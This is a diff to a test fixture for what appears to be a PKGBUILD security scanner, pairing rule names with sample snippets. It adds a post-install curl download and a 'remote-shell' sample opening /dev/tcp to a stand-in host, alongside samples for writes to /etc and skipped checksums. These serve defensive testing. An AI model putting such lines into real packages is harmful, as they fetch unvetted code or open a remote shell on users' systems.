@@ -47,6 +47,8 @@ SCANS = {
     "scriptlet-package-manager": ("x.install", "post_install() {\n  npm install x\n}"),
     "direct-exec-package-manager": ("PKGBUILD", "npx x"),
     "network-in-build": ("PKGBUILD", "build() {\n  curl -O https://e.org/x\n}"),
+    "network-in-scriptlet": ("x.install", "post_install() {\n  curl -O https://e.org/x\n}"),
+    "remote-shell": ("PKGBUILD", "exec 5<>/dev/tcp/e.org/99"),
     "writes-outside-pkgdir": ("PKGBUILD", "package() {\n  touch /etc/x\n}"),
     "checksum-skip": ("PKGBUILD", "source=(a)\nsha256sums=(SKIP)"),
     "array-subscript-unresolved": ("PKGBUILD", "source=([x]=a)"),
